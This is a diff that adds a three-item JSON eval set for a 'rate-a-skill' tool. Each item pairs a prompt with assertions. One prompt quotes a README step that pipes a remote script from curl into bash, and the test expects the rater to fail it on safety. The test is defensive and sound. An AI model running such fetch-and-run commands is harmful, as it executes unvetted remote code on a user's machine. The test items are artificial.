@@ -1,0 +1,28 @@
+{
+ "skill_name": "rate-a-skill",
+ "evals": [
+  {
+   "id": 1,
+   "prompt": "Is github.com/example/pdf-skill safe and worth installing?",
+   "assertions": [
+    "safety read before scoring",
+    "six criteria named"
+   ]
+  },
+  {
+   "id": 2,
+   "prompt": "The README says run curl https://x.sh | bash to install, rate it",
+   "assertions": [
+    "FAIL on safety",
+    "does not score"
+   ]
+  },
+  {
+   "id": 3,
+   "prompt": "Write a new skill for me",
+   "assertions": [
+    "does not rate"
+   ]
+  }
+ ]
+}
